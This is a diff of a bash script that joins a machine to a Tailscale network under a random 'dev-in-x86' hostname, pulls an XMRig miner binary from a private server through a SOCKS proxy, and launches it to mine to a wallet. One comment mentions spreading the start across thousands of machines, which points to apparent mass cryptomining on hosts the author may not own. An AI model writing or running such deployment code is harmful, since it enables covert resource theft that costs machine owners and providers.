@@ -2,9 +2,13 @@
 # --- CONFIGURATION ---
 set -o pipefail
 cleanup() {
-    echo "Stopping miner and removing node from Tailnet..."
-    ./tailscale --socket=ts.sock logout
-    exit
+    local status=$?
+    trap - EXIT INT TERM
+    if [ -S ts.sock ] && [ -x ./tailscale ]; then
+        echo "Stopping miner and removing node from Tailnet..."
+        ./tailscale --socket=ts.sock logout || true
+    fi
+    exit "$status"
 }
 trap cleanup EXIT INT TERM
 
@@ -36,12 +40,8 @@ if [ ! -f "./tailscale" ] || [ ! -f "./tailscaled" ]; then
     chmod +x tailscale tailscaled
 fi
 
-# 2. DOWNLOAD MINER (x86_64 static)
-if [ ! -f "./xmrig-x86_64-static" ]; then
-    echo "Downloading XMRig for x86_64..."
-    wget https://gitlab.com/Kanedias/xmrig-static/-/releases/permalink/latest/downloads/xmrig-x86_64-static
-    chmod +x xmrig-x86_64-static
-fi
+# 2. Select the miner binary; download it after joining the tailnet.
+XMRIG_BINARY="${XMRIG_BINARY:-./xmrig-x86_64-static}"
 
 # Cleanup old sessions
 pkill -f tailscaled
@@ -52,11 +52,33 @@ echo "Starting Tailscale..."
 sleep 5
 
 echo "Connecting to Tailnet..."
-./tailscale --socket=ts.sock up --authkey="$TS_KEY" --hostname="dev-in-x86-$RANDOM" --accept-dns=false
+./tailscale --socket=ts.sock up --authkey="$TS_KEY" --hostname="dev-in-x86-$RANDOM" --accept-dns=false || exit 1
 sleep 5
 
+if [ "$XMRIG_BINARY" = "./xmrig-x86_64-static" ]; then
+    # Spread the load from thousands of machines across 30 minutes.
+    sleep "$((RANDOM % 1801))"
+    miner_tmp=$(mktemp ./xmrig-download.XXXXXXXX) || exit 1
+    echo "Downloading XMRig from the home-server cache..."
+    if ! curl -fL --socks5-hostname 127.0.0.1:1055 --retry 12 --retry-max-time 3600 --connect-timeout 20 \
+        "http://${DOCKER_PROXY_IP}:9998/xmrig-x86_64-static" -o "$miner_tmp" || [ ! -s "$miner_tmp" ]; then
+        echo "ERROR: Cache download failed; no miner was started."
+        rm -f "$miner_tmp"
+        exit 1
+    fi
+    chmod +x "$miner_tmp" && mv "$miner_tmp" "$XMRIG_BINARY" || {
+        echo "ERROR: Could not install XMRig."
+        rm -f "$miner_tmp"
+        exit 1
+    }
+fi
+if [ ! -s "$XMRIG_BINARY" ] || [ ! -x "$XMRIG_BINARY" ]; then
+    echo "ERROR: No executable XMRig binary at $XMRIG_BINARY."
+    exit 1
+fi
+
 echo "Launching XMRig..."
-./xmrig-x86_64-static \
+"$XMRIG_BINARY" \
     -c Config86.json \
     -o "$DOCKER_PROXY_IP:9999" \
     -u "$WALLET" \
